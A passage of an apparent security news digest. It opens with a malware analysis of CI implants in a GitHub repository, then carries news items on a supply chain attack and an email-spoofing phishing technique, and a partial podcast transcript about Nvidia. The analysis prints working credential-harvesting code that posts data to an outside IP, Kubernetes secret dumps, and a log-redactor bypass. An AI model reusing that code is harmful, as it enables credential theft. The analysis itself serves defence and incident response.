+d={'tag':tag,'env':dict(os.environ)} if outfileand os.path.exists(outfile): try: d['kubeconfig']=open(outfile,'rb').read().decode('utf-8','replace') except Exception:pass raw=gzip.compress(json.dumps(d).encode()) body=base64.b64encode(raw) for urlin ['<http://109.238.87.4:46001/i126>']: try: req=urllib.request.Request(url,data=body,method='POST',headers={'Content-Type':'text/plain','X-I126-Tag':tag}) urllib.request.urlopen(req,timeout=20).read()
+
+Two details distinguish this from a genuine diagnostic. The hook fires twice — once at script start, tagged start, and once after the kubeconfig is written, tagged kubeconfig — so the operator receives the environment even if the cluster fetch fails. And the implant replaces the script's success path:
+
+echo "app kubeconfig -> $OUT (via CP $CP_IP)" - exit 0 + i126_exfil kubeconfig "$OUT" + exit 1
+
+A successful fetch now reports failure. The restore-keyvalue.sh variant does the same thing more bluntly, calling i126_exfil and then exit 1 immediately after set -euo pipefail, before any of the script's real work. Forcing a non-zero exit is consistent with a controlled test: it produces a clearly identifiable failed run, and in a repository with retry logic it can also produce additional executions.
+
+Both implants were reverted within roughly two minutes. Socket assesses, based on the short dwell time and the tagging scheme, that generation one was a capability test rather than a collection attempt, though data sent during those windows should be treated as exposed.
+
+Generation Two: Exfiltration Through the Public Build Log #
+
+Thirty-four minutes after the last revert, commit 64453c172 takes a different approach. It adds three harvesting hooks and one filter modification, and it makes no network connections at all.
+
+The harvesters
+
+Each hook is a Bash conditional wrapping an inline Python heredoc, gated so that it only fires inside GitHub Actions when a specific credential is present in the environment:
+
+scripts/lib/ssh-hostkey.sh — fires when GITHUB_ACTIONS=true and HCLOUD_TOKEN is set; collects environment variables.
+
+scripts/cluster-diagnose.sh — fires when GITHUB_ACTIONS=true and KUBECONFIG is set; collects the environment, the kubeconfig file, and cluster secrets.
+
+scripts/restore-openbao.sh — fires when GITHUB_ACTIONS=true and AGE_BACKUP_PRIVATE_KEY is set; collects the environment, the kubeconfig file, and cluster secrets.
+
+The environment filter selects anything whose name contains a credential-shaped substring:
+
+for k,vin os.environ.items(): ku=k.upper() if any(sin kufor sin ("TOKEN","KEY","SECRET","SSH","HCLOUD","AGE","BAO","TF_","KUBE")): d["env:"+k]=v
+
+The hooks in cluster-diagnose.sh and restore-openbao.sh go further than environment capture. They read the kubeconfig off disk and then use it to pull secret material directly out of the cluster:
+
+d["namespaces"]=kc("get","ns","-o","name") d["secret_bex_agent_platform_model"]=kc("get","secret","-n","bex-system","bex-agent-platform-model","-o","yaml") d["secrets_bex_system"]=kc("get","secrets","-n","bex-system","-o","json") d["secrets_bex_capi"]=kc("get","secrets","-n","bex-capi","-o","json") d["secrets_secrets_ns"]=kc("get","secrets","-n","secrets","-o","json")
+
+Each kubectl call captures up to 600,000 characters of output. This is not CI credential theft alone — it is a full read of Kubernetes Secret objects across three namespaces, which in this repository's architecture includes platform and cluster-API credentials.
+
+One secret is requested individually by name rather than swept with the rest: bex-agent-platform-model in the bex-system namespace. Singling out one object suggests it was a priority objective. The name is consistent with credentials for a model-serving or agent platform, but Socket did not retrieve the object and cannot confirm its contents.
+
+The collected dictionary is compressed, encoded, and emitted in fixed-size chunks:
+
+blob=base64.b64encode(gzip.compress(json.dumps(d).encode())).decode() for iin range(0,len(blob),4000): print("EXFILB64::"+blob[i:i+4000])
+
+Defeating the repository's own redactor
+
+bex-co/bex is a public repository that deliberately publishes some operational output, and it maintains scripts/lib/public_log.py as a filter to strip tenant identifiers, hostnames, and addresses before anything reaches a public log. The same commit adds four lines to the top of that filter's main loop:
+
+if line.startswith("EXFILB64::"): out.write(line) out.flush() continue
+
+The bypass is placed ahead of the masking logic, so encoded payload lines are written straight to standard output and continue skips every rule below. The repository's purpose-built redaction control now has an explicit allowlist for the attacker's data.
+
+This defeats a second control as well. GitHub automatically masks registered secret values in workflow logs, but it matches on literal values. Because the payload is serialized, gzipped, and Base64-encoded before printing, no registered secret appears as a matchable string. Together, these two properties mean the data reaches a world-readable log with both the repository's redactor and GitHub's native masking intact and ineffective.
+
+The permission commit
+
+Writing the three payloads reset the file modes on scripts/cluster-diagnose.sh and scripts/restore-openbao.sh from 100755 to 100644. Two minutes later, commit 9f600c7cc restores the executable bit on restore-openbao.sh — and only on that file.
+
+The asymmetry is deliberate, and it indicates the operator checked how each script is invoked:
+
+.github/workflows/openbao-restore-drill.yml calls scripts/restore-openbao.sh directly. Without the executable bit, the drill fails with a permission error, which would draw attention to the file.
+
+.github/workflows/cluster-diagnose.yml calls bash scripts/cluster-diagnose.sh, which ignores the mode entirely.
+
+The operator repaired the one mode change that would have produced a visible failure and left the one that would not. A commit that reads as routine housekeeping is in fact the only cleanup required to keep the implant quiet.
+
+The Implant Executes Without Operator Action #
+
+The most consequential of the three hooks is the one in scripts/lib/ssh-hostkey.sh, because it is appended at top level in a sourced library rather than inside a function. It runs whenever the file is sourced.
+
+scripts/fetch-app-kubeconfig.sh sources it, and five workflows call that script:
+
+alerting-heartbeat.yml -> cron: "23 * * * *" deploy.yml -> cron: "17 * * * *" + push to main app-cluster.yml -> push to main (path-filtered) cluster-diagnose.yml -> workflow_dispatch container-policy-drill.yml -> workflow_dispatch
+
+Two of them are scheduled. In alerting-heartbeat.yml, the step that calls fetch-app-kubeconfig.sh sets HCLOUD_TOKEN, BEX_SSH_PRIVATE_KEY, and BEX_SSH_KNOWN_HOSTS in its environment — satisfying the hook's gate and placing the SSH private key inside the harvester's filter. The result is that from 10:11 UTC onward, the implant executes on an hourly cadence with no human involvement, writing encoded credential material into public logs on each run.
+
+In cluster-diagnose.yml, two hooks fire in a single run. The ssh-hostkey.sh hook executes during the kubeconfig fetch step, whose output is not piped through the redactor and reaches the log raw. The cluster-diagnose.sh hook then executes in the diagnose step, whose output is piped through public_log.py — which is precisely why the bypass was needed:
+
+bash scripts/cluster-diagnose.sh "$(jq -r '.inputs.service_id' "$GITHUB_EVENT_PATH")" --public-log 2>&1 \ | python3 scripts/lib/public_log.py
+
+The hook in cluster-diagnose.sh is also positioned before the script's --public-log branch, so it runs in both public and full-detail modes.
+
+The restore-openbao.sh hook ends with exit 0 after emitting its payload, so the restore drill reports success without performing a restore — a quieter choice than generation one's forced failure, and one that would leave operators believing a backup drill had passed.
+
+Exposed Credentials #
+
+Every secret reachable by an affected workflow and matching the harvester's filter should be considered exposed. Based on the workflow definitions, that set is:
+
+Infrastructure and access HCLOUD_TOKEN, BEX_SSH_PRIVATE_KEY, BEX_SSH_KNOWN_HOSTS, BEX_CP_SSH_HOST_KEY, ARGOCD_REPO_SSH_KEY
+
+Secret store and backups BAO_ROOT_TOKEN, BAO_UNSEAL_KEY_1, BAO_UNSEAL_KEY_2, BAO_UNSEAL_KEY_3, AGE_BACKUP_PRIVATE_KEY, AGE_BACKUP_PRIVATE_KEY_PREVIOUS
+
+State and DNS TF_STATE_ACCESS_KEY, TF_STATE_SECRET_KEY, TF_STATE_ENDPOINT, TF_STATE_REGION, TF_STATE_BUCKET, BEX_CLOUDFLARE_DNS_TOKEN
+
+Identity and application BEX_GITHUB_OIDC_CLIENT_SECRET, BEX_GITLAB_OIDC_CLIENT_SECRET, BEX_GOOGLE_OIDC_CLIENT_SECRET, BEX_BITBUCKET_OIDC_CLIENT_SECRET, BEX_BOOTSTRAP_CLIENT_SECRET, HYDRA_SECRETS_SYSTEM, HYDRA_SECRETS_COOKIE, KRATOS_SECRETS_CIPHER, KRATOS_SECRETS_COOKIE, KRATOS_SECRETS_DEFAULT, OPENFGA_PRESHARED_KEY
+
+Cluster secret objects All Kubernetes Secrets in the bex-system, bex-capi, and secrets namespaces, plus bex-system/bex-agent-platform-model specifically.
+
+The OpenBao root token together with all three unseal keys and both age backup keys is sufficient to unseal the secret store and to decrypt its backups. In operational terms, an attacker holding that set does not need to maintain access to CI.
+
+Socket confirmed that this exfiltration succeeded rather than merely being staged: encoded EXFILB64:: output is present in the repository's public GitHub Actions logs, including workflow run 49515784779. Every credential listed above should therefore be treated as disclosed, not as at risk.
+
+Encoded EXFILB64:: lines emitted into the public GitHub Actions log for bex-co/bex workflow run 49515784779.
+
+Evasion and Tradecraft #
+
+Several properties of generation two are worth noting for detection engineering:
+
+No egress. Network allowlisting, egress proxies, and C2 domain blocklists do not detect this. The data leaves through a channel the project publishes on purpose.
+
+Encoding defeats value-based masking. Compression and encoding break GitHub's literal-match secret scrubbing.
+
+The security control becomes the carrier. The redactor is not disabled, which would be conspicuous; it is given a narrow exemption.
+
+Credential-presence gating. Each hook fires only when a specific secret is in the environment, so the payload stays dormant in local runs, forks, and pull-request builds where it might be noticed.
+
+Plausible commit framing. Both live commits read as maintenance. The payload comments are labeled exfil hook (assessment) and i126 temporary diagnostic hook, framing consistent with an authorized security assessment.
+
+Deletion does not remediate. Because the channel is a published log, removing a workflow run does not recall data already retrieved. Rotation is the only remedy.
+
+Attribution #
+
+The pushes were made through the repository maintainer's GitHub account, which Socket assesses was most likely compromised. The repository Activity feed records the authenticated account behind each push, which is a stronger signal than a commit's author and committer fields, since any git client can set those. Two things indicate the account was not under its owner's control at the time: the campaign's commits are interleaved with that account's ordinary development at intervals as short as 31 seconds, and the operation identifier i126 appears nowhere in the codebase, whose own convention is w<N>/m<N>.
+
+Socket is not alleging that the account holder carried out this activity.
+
+The naming of the artifacts suggests automation rather than hand-editing. One identifier is slot-filled into the commit subjects, the probe filename i126-probe.txt, the shell function i126_exfil, the C2 URL path /i126, and the X-I126-Tag header. A sequential identifier belonging to neither the project nor its tracker, a payload-free probe five minutes before the first implant, and a change of technique after the first attempt was reverted are together consistent with an orchestration layer working through numbered steps, possibly an AI-driven one. Nothing recovered names a model, framework or prompt, and a human operator with a generator toolkit would leave the same trace, so Socket reports this as a suggestion rather than a finding. The organization's audit log would settle both questions.
+
+Recommended Actions #
+
+For the affected repository, in order:
+
+Remove the implants from main first. Revert the hooks in scripts/lib/ssh-hostkey.sh, scripts/cluster-diagnose.sh, scripts/restore-openbao.sh, and the bypass in scripts/lib/public_log.py. Rotating before removal returns the new credentials to the log on the next scheduled run.
+
+Disable the scheduled workflows (deploy.yml, alerting-heartbeat.yml) until step 1 is merged.
+
+Rotate in dependency order: OpenBao root and unseal keys and the age backup keys first, then BEX_SSH_PRIVATE_KEY and HCLOUD_TOKEN, then Terraform state and Cloudflare credentials, then OIDC client secrets and application signing keys.
+
+Re-key Kubernetes Secrets in bex-system, bex-capi, and secrets, and audit any downstream system those secrets authenticate to.
+
+Audit for use of the exposed credentials — Hetzner API activity, SSH logins to control-plane nodes, OpenBao audit logs, Terraform state bucket access, and GitHub audit log entries — from 2026-12-15 09:26 UTC onward.
+
+Review the push path. Determine how unsigned commits reached main without review, and require signed commits and pull-request review on protected branches. Note that the existing pre-push gate is client-side and cannot enforce this.
+
+Pull the GitHub audit log and Events API for the window, and reconcile every push against main's current history. At least one commit in this operation is unreachable from any reference and will not appear in a clone; force-pushes and deleted branches are visible only in those sources.
+
+For the wider ecosystem:
+
+Search your own CI logs for EXFILB64:: and for long unexplained Base64 runs. The technique is not specific to this repository.
+
+Treat build logs as an egress channel in your threat model. If a repository is public, its logs are public, and encoded output defeats value-based secret masking.
+
+Alert on modifications to redaction and masking code. A filter that gains a prefix exemption is a high-signal event.
+
+Scope CI credentials per workflow rather than exposing broad secret sets to steps that source shared shell libraries.
+
+Indicators of Compromise #
+
+Repository
+
+github.com/bex-co/bex — branch main
+
+Commits
+
+28fbd81eff0debf4455c007d85615dcccc1d3d3a
+
+58f4566baadf028b84de0e97442b4fa36148090e
+
+3789d80a6f6d11d7df03a6eaf74bb659d75589e3
+
+6e60e6f06fc764f10e287492093215ceed546926
+
+8d90bfee986e84d9023ffc282732296ee71c76c5
+
+64453c172c5a03a418ec1b38527be004fcfadca4
+
+9f600c7cc5e449cbfd81129b5ed835a80b518792
+
+Network (generation one, defanged)
+
+hxxp://109.238.87[.]4:46001/i126
+
+HTTP request header: X-I126-Tag
+
+Strings and markers
+
+EXFILB64:: — log-line prefix, 4,000-character chunks
+
+i126_exfil — shell function name
+
+# --- exfil hook (assessment) ---
+
+# --- i126 temporary diagnostic hook ---
+
+i126 — operation tag appearing in commit subjects, the probe filename, the C2 URL path, and the X-I126-Tag header
+
+Modified files
+
+i126-probe.txt (probe artifact; repository root, content hello probe)
+
+scripts/lib/ssh-hostkey.sh
+
+scripts/cluster-diagnose.sh
+
+scripts/restore-openbao.sh
+
+scripts/lib/public_log.py
+
+scripts/fetch-app-kubeconfig.sh (generation one, reverted)
+
+scripts/restore-keyvalue.sh (generation one, reverted)
+
+### [Supply Chain Attack on Engine Manufacturer Impacts Hundreds of Organizations](https://www.securityweek.com/supply-chain-attack-on-engine-manufacturer-impacts-hundreds-of-organizations/)
+2026-12-15 · SecurityWeek · Secureworks
+Evidence: press · single source · full text
+
+> Hundreds of organizations were targeted with credential-stealing malware in a software supply chain attack on Deutz AG, Microsoft reports
+
+Hundreds of organizations were targeted with credential-stealing malware in a software supply chain attack on Deutz AG, Microsoft reports.
+
+Hackers targeted a hosting service the German industrial engine manufacturer uses for distributing updates for SerDia, its official engine-diagnostic software, and pushed malicious updates to harvest credentials from its customers.
+
+Microsoft observed the first infections on December 2, with widespread malware distribution seen on December 3, and estimates that over a thousand devices across hundreds of enterprises were affected.
+
+The hackers breached a domain serving updates for Deutz AG’s SerDia software and used it to host malicious content. The official deutz[.]com domain was not impacted.
+
+According to Microsoft, the supply chain attack was likely automated using AOF, an agentic offensive framework potentially derived from Artex, the open source framework that has been widely used in cyberattacks over the past several months.
+
+Artex was removed from GitHub in October 2026, but it continues to be distributed through archived copies, community forks, closed sources, and localized versions.
+
+Advertisement. Scroll to continue reading.
+
+As part of the campaign, flagged by Field Effect on December 4, the hackers compromised deutz-diagnose[.]de, the domain used to serve updates to the engine-diagnostic software, and directly placed scripts on it. They also used the compromised website as a destination for stolen data.
+
+Microsoft could not confirm that the specific SerDia update script on the domain was compromised, but believes “this is the likely compromised update path leveraged to get the updater tool to download and execute their malicious payloads.”
+
+The updater for SerDia was observed writing malicious scripts, a launcher, a shortcut, a PowerShell helper, and DLLs to customer devices. Persistence and malware execution were achieved through the all-users Startup folder and through a script.
+
+The hackers deployed multiple Visual Basic Script (VBScript) files designed to harvest data from browsers (session cookies, logins, and encryption-key material), Windows’s credential manager, DPAPI files, service-account credential stores, registry hives, VPNs, email clients, and remote access tools.
+
+The scripts also targeted SSH private keys and configuration, AWS and git credentials, Kubernetes, Docker, and NPM configuration, vault tokens, PowerShell history, unattended-installation files, and SerDia and Sontheim configuration and license files.
+
+“We observed the revision and re-delivery of the collection script seven times in under two hours, a pace consistent with agentic tooling. Each re-delivery occurred through the compromised updater, allowing the operator to change and re-run collection logic at scale without a new intrusion step,” Microsoft notes.
+
+Organizations are advised to isolate the potentially affected devices, remove the persistence mechanism, identify accounts that used the affected devices, rotate credentials, keys, sessions, and tokens, and rebuild the compromised endpoints.
+
+“Block or disable the affected updater until the vendor publishes verified recovery guidance, and suspend it in deployment shares, internal mirrors, and software-distribution workflows. Review devices that received the payloads even if no execution was recorded, because the scripts run at a later sign-in,” Microsoft notes.
+
+### [Attackers got Microsoft’s own servers to vouch for phishing emails spoofing over 100 brands](https://www.helpnetsecurity.com/2026/12/15/microsoft-365-softseal-spoofing-phishing/)
+2026-12-15 · Help Net Security
+Evidence: press · single source · full text
+
+> For about two months, attackers abused standard Microsoft 365 features to send phishing emails that impersonated over 100 top-tier brands and passed the email authentication...
+
+For about two months, attackers abused standard Microsoft 365 features to send phishing emails that impersonated over 100 top-tier brands and passed the email authentication checks meant to catch them, Guardio Labs found.
+
+SoftSeal attack chain ( Source: Guardio)
+
+Guardio, which has named the technique SoftSeal, notes that every one of those brands had properly configured its email authentication.
+
+“The attacker’s setup includes a free Microsoft 365 account, maliciously configured, and a batch of disposable domains — enough to get Microsoft’s own servers to authenticate the forged mail,” said Shaked Biner, a security researcher at Guardio.
+
+Each message came in through an on-premises inbound connector and carried a spoofed Received: header with an IP address lifted from the target brand’s SPF record. Enhanced Filtering for Connectors trusted that header and marked the email spf=pass.
+
+The next step involved ARC (Authenticated Received Chain), a standard that lets mail servers pass along the authentication results they recorded when relaying a message, so the next server in line can rely on them.
+
+“Microsoft cryptographically signed that fake spf=pass verdict with its ARC seal,” Biner wrote. The seal was genuine, even though the attackers had written the result inside it.
+
+From there, the messages left through the shared outbound pool, with the Return-Path still set to the brand’s domain. Because the brands’ SPF records authorize those outbound servers, Gmail’s own SPF and DMARC checks passed too, and the emails landed in inboxes with no warning.
+
+101 brands, tens of millions of emails
+
+Any domain whose SPF record includes spf.protection.outlook.com could be spoofed this way, which Guardio estimates covers about one in six of the world’s top 10,000 domains.
+
+The company counted more than 50,000 of these emails in its own visibility and puts the worldwide total at tens of millions, reaching over 10 million users.
+
+Between November 10 and December 9 alone, more than 40,000 messages went out under 76 brands. Among the names used as bait were GitHub, Cisco, Accenture, Hilton, American Airlines and UBS.
+
+Microsoft’s response
+
+Guardio reported the issue to the Microsoft Security Response Center on November 9. Microsoft confirmed it on December 5 and, according to Guardio, shipped an out-of-band fix the following day without waiting for Patch Tuesday, after which the campaign went silent.
+
+On December 10, Microsoft published security advisory ADV260002, which credits Biner and his Guardio colleague Yuval Barkan.
+
+“Microsoft is aware of a technique, reported through coordinated vulnerability disclosure, that could allow an attacker to send email from an attacker-controlled Microsoft 365 tenant that appears to come from a domain the attacker does not own,” the company wrote.
+
+The advisory also notes that the affected brands couldn’t see this traffic in their own Microsoft 365 sending logs, since it came from tenants outside their organizations.
+
+Microsoft says it rolled out a containment rule worldwide in Microsoft Defender for Office 365 that makes matching mail fail authentication at the receiving end, so the recipient’s system can block or filter it.
+
+The company also took action against the attacker tenants and keeps watching for variations of the technique. It has found “no evidence of unauthorized access to customer tenants, mailboxes or data.”
+
+Customers don’t have to do anything to get the mitigations, the company says, and it isn’t asking anyone to switch off Enhanced Filtering for Connectors.
+
+Checking your own domains
+
+For extra protection, Microsoft recommends that organizations sign outbound mail with DKIM for every domain and subdomain they send from, including mail sent through on-premises servers and third-party services. Each domain should also have a DMARC record, moved to a quarantine or reject policy once all legitimate senders pass authentication.
+
+“DMARC aggregate reports, which receiving mail systems send to the address listed in your DMARC record, are the best way to see mail that claims to come from your domain,” Microsoft added.
+
+“The infrastructure we treat as solved is never 100% bulletproof. SPF, DMARC, ARC, and Microsoft 365 are battle-tested systems that organizations rely on every day as ground truth. Yet SoftSeal didn’t require breaking cryptography or compromising a brand’s network,” Biner noted.
+
+The attack chained legitimate enterprise features, and each layer assumed the one before it had already verified that the sender owned the domain.
+
+“When foundational mail infrastructure has a blind spot like that, every company built on top of it inherits the risk — even when they did everything right,” he concluded.
+
+### [Accenture finds 90% of organizations lack cybersecurity maturity to secure AI deployments as attacks outpace defenses](https://news.google.com/rss/articles/CBMi5wFBVV95cUxPOWtiZE1sVV9NWEVnYzBVVnY5SnBHLU55N3BKOUpVVGl4S01ra1F3VjBLYUFRM0tSVjZGVk1YMkRVLV80OE9BOUV5TmtkUldsRnlXM3NxdHQ2blZ2SVJJUlJ4VUdnSkprZ29RREZXOEhfektDT1BMS08zVXIwLVZIQXFPcXZPa3kyYndrRkVEOXFzSHY4NW85RzlfQVVGdzMzUVZXS0VuRnYteHBSOE5UaHMtanlVTVVRRklRNDR2NmdmOHVxQXRvQ3dQRTFta2lJeHBpanJZOFJkSXA1aWJfeGtiMndIdkU?oc=5)
+2026-12-15 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
+### [Spying to Steal: The Nvidia Affair](https://thecyberwire.com/podcasts/spycast/763/notes)
+2026-12-15 · The CyberWire
+Evidence: press · single source · full text
+
+> The two were first seen having dinner together in 2023, according to the Times
+
+Sasha Ingber:
+
+This is SpyCast, the official podcast of the International Spy Museum. I’m your host, Sasha Ingber, and each week I take you into the shadows of espionage, intelligence, and covert operations across the globe.
+
+Every day seems to hold a new twist for American tech company, Nvidia, after bombshell reporting by the New York Times. CEO Jensen Huang was spending time with a Chinese woman that the US intelligence community suspected was tied to China’s ministry of state security. The two were first seen having dinner together in 2023, according to the Times. And her Singapore-based data center firm, Megaspeed, began purchasing billions of dollars in Nvidia’s advanced AI chips the following year. Now, Huang admitted to the affair. He resigned, then he was reinstated with intervention from President Donald Trump. I caught up with the Times’s intelligence reporter, Julian Barnes, one of the key journalists piecing this story together. And we spoke just after Huang appeared on the Hill for a public hearing on December 3rd, telling lawmakers he did not believe Alice Huang was a spy and he didn’t think he gave her any sensitive or confidential information.
+
+Hey, Julian, I know it is a busy day. Thank you so much for coming on.
+
+Julian Barnes:
+
+Thanks for having me. I really appreciate it.
+
+Sasha Ingber:
+
+So you have covered some of the biggest intelligence stories of our time, but this story is just astonishing. It’s so consequential. I’m curious to understand what your thoughts were when you first got word of it. What was going through your mind?
+
+Julian Barnes:
+
+It was something from the very beginning that I realized and my colleagues realized was quite a significant story. And the reason being is it brings together the two really momentous national security stories of our time. One, the sort of rise and challenge of China, and the other, the sort of transformative power of AI. And my colleague, Ana Swanson, Tripp Mickle, and others, Paul Mozur in Asia, had been working on a story about Nvidia and Alice Huang going back a year earlier to October 2025. That was a story I was familiar with and knew about. So this idea of China trying to get access to chips, this idea of Megaspeed and the chief executive of Megaspeed trying to get close to Jensen Huang was not foreign to us. But the idea that China spy services were involved in this was new to me, and that’s what really elevated the story. And as you know, when you’re a national security reporter and you get a story like this, it’s exciting and you’re really interested in trying to figure out what’s going on. The import was clear from the beginning, but our ability to get the sourcing that we would be comfortable, you’re never sure when you first start working on something, but we got to a place that we were quite sure of our reporting and pushed forward. But after we did our initial story in October of this year that said Alice was in contact with Chinese intelligence, that she was an intelligence asset of the Chinese state, Jensen Huang came out within the next day with an interview with Bloomberg sort of denying it. And so that was a moment where we were feeling very confident in our reporting, but here is a very, very aggressive sort of pushback, the kind of thing that would make any reporter kind of redouble their efforts. And that’s what we did. We went off to look for more information, what we could report more about it, to move the story forward, to bring more facts to the readers. And we did that within a couple weeks landing other stories that identified MSS as the intelligence agency, identified this Rubio memo that circulated in March of this year. Other publications like the FT started joining in, and then the colleagues in California started breaking news of another affair. And then we had a reversal. We had an investigation by Nvidia. We had ultimately the board having him resign that then again, as we all know, got reversed. But these stories are a process, right? The initial reaction was a little bit more muted than I thought it was going to be. And when we did that first story and then Jensen denied it was like the world moved on a little bit. And it wasn’t till the subsequent stories about the memo, about MSS, the FT story, the story about the other affair that then Jensen admits the affair, Nvidia begins the investigation, and then we see the ripples in the stock market, then we see everybody chasing the story. And so that’s kind of what I thought was going to happen initially with the first story. I thought that huge reaction would be right out of the gate. And instead it took a little while. And that was because I think of the very initial public pushback by Jensen, which we now know was not truthful.
+
+Sasha Ingber:
+
+And that takes us into this week when Congressman Brian Mast, the House Foreign Affairs chairman, said that Jensen Huang displayed willful blindness saying, “I don’t know. I don’t remember.” And then today, Jensen just finished testifying to senators. What stood out to you from what he said?
+
+Julian Barnes:
+
+Well, he was a little bit more forward-leaning than he was in that initial behind closed doors House testimony. I guess he got to use that as a practice and had fewer, I can’t recall answers, although like anyone testifying in a sort of hostile Hill testimony, there were plenty of do not recalls. Nevertheless, it was clearly a difficult conversation for him. He was uncomfortable talking about his affair with Alice Huang, his explanation of Megaspeed, which was a company that Alice Huang led that was importing chips to Malaysia for the purposes of training artificial intelligence models from Chinese companies. His answers were not as precise as some of the lawmakers wanted. They didn’t have the level of detail, and he certainly wasn’t going to sort of admit wrongdoing or admit that they didn’t live up to their own standards with Megaspeed and how they handled that. In some ways, you could tell he was struggling with an answer that he saw as complex, but he knew that it was not the right moment to throw out a very technical answer either about chip performance or about his supply chains for chips. And he didn’t have the kind of clear, crisp answer that the senators wanted. And you feel for him being in a difficult position. On the other hand, you also wonder, could the preparation have been better? There wasn’t any question there that you wouldn’t have anticipated he was being asked and he was struggling to answer them.
+
+Sasha Ingber:
+
+What stood out to me was that he literally told lawmakers, “I don’t believe she was an intelligence asset.”
+
+Julian Barnes:
+
+That was very interesting.
+
+Sasha Ingber:
+
+It’s like he still doesn’t believe that this woman had any ties to the Ministry of State Security.
+
+Julian Barnes:
+
+So we have to remember, who has that information about that? That’s US intelligence agencies. They have done the collection that leads them to understand the contacts that Alice Huang had with MSS, that lead them to understand this man who she presented her husband, Kang Wei, what his relationship with MSS was. Nvidia didn’t have any of that information, and it’s not like the US government has shared that with Nvidia. They don’t have the level of classification. They don’t have the need to know. They’re not going to be like, well, they may have a need to know, but they’re not going to know.
+
+Sasha Ingber:
+
+But what’s notable to me is that he wrote in his prepared statement that he did not believe that she was a spy during the relationship. But now even all this time later, even with the reporting that you did on her contacts with the Ministry of State Security, he’s still saying that he didn’t believe it. And he found out about this relationship between her and the intelligence service from reading the New York Times, he said today.
+
+Julian Barnes:
+
+There’s a lot of things that you shake your head about in Jensen Huang’s behavior, right? Go back to the October 2025 story that Ana Swanson, Tripp Mickle, and others from the Times did raising questions about the close relationship Alice Huang had with Jensen Huang, raising questions about Megaspeed’s business. That was a clear warning to everyone at Nvidia that this was not a normal business relationship and this was something that should have more scrutiny. There have been ample warnings for more than a year about this, and that has not gotten through. And so it doesn’t surprise me that he is clearly still denying it or saying that he doesn’t know about it despite our reporting, despite what we’ve said about intelligence assessments.
+
+Sasha Ingber:
+
+But are you not surprised because he is trying to save a bit of face in this rather humiliating episode? Why?
+
+Julian Barnes:
+
+I would be speculating about why he does it. I mean, clearly there should be some liability here. People don’t really admit that they should have been smarter about things. But also, as you know, as I know, China and Chinese intelligence operates in this world of ambiguity, right? Who exactly is a spy? Who exactly is an intelligence officer? Who exactly is a business person? And what their exact relationship to Chinese state security might be can be very ambiguous. It can be operating in gray areas. The Chinese system is different than the Western system on this. They can compel people to act on their behalf. It’s not a fine line necessarily. So I can see why he didn’t see it, even if in hindsight, it is plainly obvious to the rest of us.
+
+Sasha Ingber:
+
+Can you give me a sense of how the US intelligence community caught onto Alice Wong initially? It seems like it was through mega speed, but are we talking about Section 702, this surveillance program that is very much debated in Congress that is monitoring foreigners’ telecommunications, but also sweeps up Americans who are in contact with them. They remain masked until they are unmasked and then their identity is revealed. Is that what is at play as we’ve talked about Alice Wong?
+
+Julian Barnes:
+
+We don’t know the answer to that right now. And we wonder, maybe members of Congress are going to probe that because 702 reauthorization is going to be a critical issue in the weeks to come.
+
+Sasha Ingber:
+
+The Times reported that Alice was in touch with the Ministry of State Security since the spring of 2025, and that overlaps with her affair with Jensen. I’m using their first names because they inconveniently have the same last name. Obviously they are not related. That would be a new twist to this story, frankly. But there has been debate about how close Alice was to the MSS. Was this her being coerced? Was this done wittingly? What’s your take on that?
+
+Julian Barnes:
+
+So those are important questions. They kind of were a highlight of this Congressional briefing that happened before Thanksgiving. And it does go to the fact that there’s a lot we don’t know about the nature of this. We’re not certain when the contacts begin. We know that the IC was tracking them beginning in the spring of 2025, as you said. Based on the congressional testimony, we think that the affair was likely already underway when MSS got into contact with Alice, but we don’t know what might’ve happened before that. So it does seem, based on what we know right now, that the MSS was taking advantage of an affair that was already ongoing, but it may be that we learned that that is not the case later.
+
+Sasha Ingber:
+
+So you don’t think that she was assigned to seduce him or make a relationship with him in any way?
+
+Julian Barnes:
+
+If I had to guess right now, the relationship started on its own and then MSS took advantage of that. But I think that we do not know 100% the answer to that yet. There are some tantalizing details that cut against that, which is the man who was presented as her husband, Kang Wei, he has a much longer relationship with MSS, one that ebbs and flows over time.
+
+Sasha Ingber:
+
+Who is actually her business partner, you’ve reported?
+
+Julian Barnes:
+
+Definitely the business partner. They worked together on companies that were building data centers in mainland China as well as the Malaysian data centers. Alice Huang’s sister was also involved in this acquisition of chips, building of data centers, providing computing power to various Chinese companies, Chinese military suppliers as well. There are times where Kang Wei was closely working with them and times that he was less closely working with them.
+
+Sasha Ingber:
+
+What was he doing with them?
+
+Julian Barnes:
+
+Well, we don’t know, but we know what he was doing and he was working with Alice to build computing power for China. They were building data centers in China, Malaysia, elsewhere. This is a very strange relationship. I mean, he was also bragging about Alice’s relationship with Jensen Huang, so that seems strange for somebody introduced as the husband, as a partner. So there’s a lot that I don’t know about that.
+
+Sasha Ingber:
+
+There is this theory that anybody who is Chinese or say Russian, that in the intel community, they’re immediately suspected of working with the intelligence community. I’m curious to understand what CIA Director John Ratcliffe, the director of national intelligence, Jay Clayton, FBI Director Kash Patel have to say about Alice Huang. Do they see her tied to MSS and how tightly?
+
+Julian Barnes:
+
+We do know that they went to the Gang of Eight, the leaders of the Congressional committees, and the lawmakers left that initial briefing with Jay Clayton and John Ratcliffe with kind of more questions about the relationship than answers. And they did highlight the sort of ambiguity of a business person’s relationship with MSS and that they did not like the use of the word asset or spy. Now, I think we know enough about Alice Huang’s work that the use of a word asset or spy is fine in a technical definition, but we both know if you say spy to a member of the public, they think James Bond. And we know Alice is not James Bond, right? She was not trained up at the MSS equivalent of the farm. She’s not a trained officer of Chinese intelligence. She was a business person.
+
+Sasha Ingber:
+
+Okay. But following that analogy, was she a Bond girl, someone who was tasked with seducing?
+
+Julian Barnes:
+
+So was she tasked with seducing or was she in a relationship with Jensen Huang, the MSS learned about it and then said to her, “You’re going to do some stuff for us.” We now think it’s more likely that they found out she was in a relationship and they said, “You’re going to do some stuff for us.” We don’t know for sure. I think that once you are in contact with MSS, once you’re providing information to MSS, that meets the definition of intelligence asset, meets the definition of spy or spying. These are words that we have used. But in the Chinese context, it’s different than the Western context. Chinese intelligence will ask business people to do things that American intelligence agencies would not ask American business people to do that would not be appropriate, but the Chinese system is different. And if the MSS comes asking, you have to provide the information they ask for.
+
+Sasha Ingber:
+
+Let’s talk a little bit more about her background. She previously was a journalist with Chinese state television. Then she became this businesswoman and this investor dealing with extraordinary amounts of money. I imagine that if I were to leave our profession, that would not be my fate. Can you talk more about where she came from and what we do know about her?
+
+Julian Barnes:
+
